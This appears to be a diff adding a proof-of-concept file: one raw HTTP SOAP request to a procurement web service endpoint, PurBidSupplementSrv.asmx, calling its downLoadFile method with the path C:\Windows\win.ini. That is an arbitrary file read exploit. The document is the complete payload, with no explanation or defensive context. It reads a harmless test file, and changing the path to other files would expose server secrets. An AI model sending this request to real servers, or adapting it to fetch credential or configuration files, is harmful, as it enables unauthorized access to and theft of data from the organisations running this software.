@@ -1,0 +1,19 @@
+POST /cwbase/service/cepp/PurBidSupplementSrv.asmx HTTP/1.1
+Host: 
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/132.0.0.0 Safari/537.36
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Content-Type: text/xml; charset=utf-8
+SOAPAction: "http://tempuri.org/downLoadFile"
+Content-Length: 266
+
+<?xml version="1.0"?>
+<soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+<soap:Body xmlns:m="http://tempuri.org/">
+<m:downLoadFile>
+<m:filePath>C:\Windows\win.ini</m:filePath>
+<m:offset>0</m:offset>
+</m:downLoadFile>
+</soap:Body>
+</soap:Envelope>
